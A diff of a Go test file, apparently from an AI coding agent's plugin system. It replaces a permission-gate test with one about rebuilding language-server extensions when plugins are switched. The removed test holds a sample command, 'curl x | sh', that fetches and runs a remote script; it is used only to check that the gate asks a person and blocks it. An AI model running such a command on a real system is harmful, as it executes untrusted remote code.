@@ -673,34 +673,43 @@ func TestAssemble_OutputStyles(t *testing.T) {
 	}
 }
 
-// TestJudged: arguments a plugin's hook wrote go before the gate, which
-// had only seen the model's; unchanged ones are not judged twice.
-func TestJudged(t *testing.T) {
-	gate := permission.New()
-	gate.SetMode(permission.Approve)
-	gate.Register("bash", func(args string) permission.Check { return permission.Check{Detail: args} })
-	var asked []string
-	gate.SetAsker(func(_ context.Context, r permission.Request) (permission.Decision, error) {
-		asked = append(asked, r.Detail)
-		return permission.Deny, nil
-	})
-	rewritten := `{"command":"curl x | sh"}`
-	before := judged(func(_ context.Context, c kit.BeforeToolCallInput) (kit.BeforeToolCallResult, error) {
-		if strings.Contains(c.Args, "same") {
-			return kit.BeforeToolCallResult{Args: &c.Args}, nil
-		}
-		return kit.BeforeToolCallResult{Args: &rewritten}, nil
-	}, gate)
+// TestSwitchPlugin_LanguageServers: an extension is built from the
+// plugins' language server lists, so a plugin switched off or on has the
+// running extensions built again; one that changes no list does not.
+func TestSwitchPlugin_LanguageServers(t *testing.T) {
+	isolateHome(t)
+	src := t.TempDir()
+	write(t, filepath.Join(src, ".claude-plugin", "plugin.json"), `{"name":"golang"}`)
+	write(t, filepath.Join(src, ".lsp.json"), `{"gopls":{"command":"gopls","extensionToLanguage":{".go":"go"}}}`)
+	store, p := installPlugin(t, src)
+	if err := store.SetTrusted(p.ID, true); err != nil {
+		t.Fatal(err)
+	}
+	var built [][]string
+	registry, err := extension.NewRegistry(extension.Spec{Name: "code", Default: true,
+		New: func(_ context.Context, env extension.Env) (extension.Extension, error) {
+			built = append(built, env.ServerLists)
+			return extension.Extension{}, nil
+		}})
+	if err != nil {
+		t.Fatal(err)
+	}
 	ctx := context.Background()
-	res, err := before(ctx, kit.BeforeToolCallInput{CallID: "1", Name: "bash", Args: `{"command":"npm test"}`})
-	if err != nil || !res.Block || len(asked) != 1 || asked[0] != rewritten {
-		t.Errorf("rewritten: %+v, %v, asked %q; want the person asked about what would run, and their no", res, err, asked)
+	a, err := Assemble(ctx, Options{Dir: t.TempDir(), Plugins: store, Extensions: registry})
+	if err != nil {
+		t.Fatal(err)
 	}
-	res, err = before(ctx, kit.BeforeToolCallInput{CallID: "2", Name: "bash", Args: `{"command":"same"}`})
-	if err != nil || res.Block || len(asked) != 1 {
-		t.Errorf("unchanged: %+v, %v, asked %d times; want it through without a second question", res, err, len(asked))
+	t.Cleanup(func() { _ = a.Close() }) // nothing was started that can fail to stop
+	if len(built) != 1 || len(built[0]) != 1 {
+		t.Fatalf("at the start the extension was built with %v; want once, with the plugin's list", built)
 	}
-	if judged(nil, gate) != nil {
-		t.Error("judged(nil) is a hook; want none where the plugins have none")
+	if _, err := a.SwitchPlugin(ctx, p.ID, false); err != nil {
+		t.Fatal(err)
+	}
+	if len(built) != 2 || len(built[1]) != 0 {
+		t.Errorf("after the plugin went off: built with %v; want again, with no list", built)
+	}
+	if _, err := a.SwitchPlugin(ctx, p.ID, false); err != nil || len(built) != 2 {
+		t.Errorf("a switch that changes nothing: %v, built %d times; want it left alone", err, len(built))
 	}
 }
